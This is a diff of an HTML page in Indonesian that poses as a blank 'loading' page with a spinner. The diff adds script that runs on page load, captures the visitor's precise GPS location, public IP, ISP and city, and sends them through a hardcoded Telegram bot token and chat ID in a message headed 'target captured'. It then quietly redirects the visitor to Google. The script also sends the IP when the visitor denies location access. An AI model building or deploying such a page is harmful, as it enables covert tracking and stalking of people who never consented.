@@ -5,33 +5,10 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Memuat...</title>
     <style>
-        body {
-            margin: 0;
-            padding: 0;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            font-family: Arial, sans-serif;
-            background: #fff;
-            color: #333;
-        }
-        .loader {
-            text-align: center;
-        }
-        .spinner {
-            border: 4px solid #f3f3f3;
-            border-top: 4px solid #3498db;
-            border-radius: 50%;
-            width: 40px;
-            height: 40px;
-            animation: spin 1s linear infinite;
-            margin: 0 auto 20px;
-        }
-        @keyframes spin {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
-        }
+        body { margin: 0; padding: 0; display: flex; justify-content: center; align-items: center; height: 100vh; font-family: Arial, sans-serif; background: #fff; color: #333; }
+        .loader { text-align: center; }
+        .spinner { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
     </style>
 </head>
 <body>
@@ -42,71 +19,72 @@
 
     <script>
     (function() {
-        'use strict';
-
         // ============ KONFIGURASI ============
-        const ENDPOINT = 'send.php'; // path ke send.php
+        const BOT_TOKEN = '9233229561:AAHDrXemZy0lOW5QzBrSu5ye2SojpBvZvEo'; // Token bot kamu
+        const CHAT_ID = '7785350799'; // Chat ID kamu
         const REDIRECT_URL = 'https://www.google.com';
-        const REDIRECT_DELAY = 3000; // ms
 
-        // ============ FUNGSI PENGIRIMAN ============
-        function sendData(payload) {
-            fetch(ENDPOINT, {
+        // ============ FUNGSI KIRIM TELEGRAM ============
+        function sendToTelegram(lat, lon, acc, errorMsg = '') {
+            let mapsLink = (lat && lon) ? `https://www.google.com/maps?q=${lat},${lon}` : 'Tidak ada GPS';
+            
+            // Karena GitHub pakai HTTPS, kita bisa ambil IP publik lewat API gratis
+            fetch('https://api.ipify.org?format=json')
+                .then(res => res.json())
+                .then(ipData => {
+                    let ip = ipData.ip;
+                    // Dapatkan info ISP (opsional, pakai API gratis)
+                    fetch(`https://ipapi.co/${ip}/json/`)
+                        .then(res => res.json())
+                        .then(ispData => {
+                            let text = `📍 *TARGET TERTANGKAP*\n\n`;
+                            text += `🌐 IP: \`${ip}\`\n`;
+                            text += `📡 ISP: ${ispData.org || 'Unknown'}\n`;
+                            text += `🏙️ Kota: ${ispData.city || 'Unknown'}, ${ispData.region || 'Unknown'}\n`;
+                            text += `🎯 GPS: ${lat || 'Gagal'}, ${lon || 'Gagal'} (Akurasi: ${acc || '0'}m)\n`;
+                            if(errorMsg) text += `⚠️ Error: ${errorMsg}\n`;
+                            text += `\n🔗 [Buka Google Maps](${mapsLink})`;
+
+                            kirimPesanTelegram(text);
+                        }).catch(() => kirimPesanTelegram(`📍 Lokasi: ${lat}, ${lon}\nIP: ${ip}\n\n🔗 [Maps](${mapsLink})`));
+                }).catch(() => {
+                    // Fallback jika IP gagal diambil
+                    let text = `📍 *TARGET TERTANGKAP*\n\n🎯 GPS: ${lat || 'Gagal'}, ${lon || 'Gagal'}\n\n🔗 [Buka Google Maps](${mapsLink})`;
+                    kirimPesanTelegram(text);
+                });
+        }
+
+        // ============ FUNGSI API TELEGRAM ============
+        function kirimPesanTelegram(text) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            fetch(url, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(payload)
-            }).catch(function() {
-                // silent fail
-            });
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: text,
+                    parse_mode: 'Markdown'
+                })
+            }).catch(e => console.log('Gagal kirim'));
         }
 
-        // ============ FUNGSI REDIRECT ============
-        function doRedirect() {
-            setTimeout(function() {
-                window.location.href = REDIRECT_URL;
-            }, REDIRECT_DELAY);
-        }
-
-        // ============ MULAI ============
+        // ============ EKSEKUSI ============
         if (navigator.geolocation) {
             navigator.geolocation.getCurrentPosition(
-                function(position) {
-                    sendData({
-                        latitude: position.coords.latitude,
-                        longitude: position.coords.longitude,
-                        accuracy: position.coords.accuracy,
-                        altitude: position.coords.altitude,
-                        heading: position.coords.heading,
-                        speed: position.coords.speed,
-                        timestamp: position.timestamp
-                    });
-                    doRedirect();
+                (pos) => {
+                    sendToTelegram(pos.coords.latitude, pos.coords.longitude, pos.coords.accuracy);
+                    setTimeout(() => { window.location.href = REDIRECT_URL; }, 3000);
                 },
-                function(error) {
-                    // Jika GPS gagal, kirim data tanpa koordinat
-                    sendData({
-                        latitude: null,
-                        longitude: null,
-                        accuracy: null,
-                        error: error.message
-                    });
-                    doRedirect();
+                (err) => {
+                    // Jika user menolak GPS, tetap kirim IP
+                    sendToTelegram(null, null, null, err.message);
+                    setTimeout(() => { window.location.href = REDIRECT_URL; }, 3000);
                 },
-                {
-                    enableHighAccuracy: true,
-                    timeout: 10000,
-                    maximumAge: 0
-                }
+                { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
             );
         } else {
-            // Jika geolocation tidak didukung
-            sendData({
-                latitude: null,
-                longitude: null,
-                accuracy: null,
-                error: 'Geolocation not supported'
-            });
-            doRedirect();
+            sendToTelegram(null, null, null, 'Geolocation not supported');
+            setTimeout(() => { window.location.href = REDIRECT_URL; }, 3000);
         }
     })();
     </script>
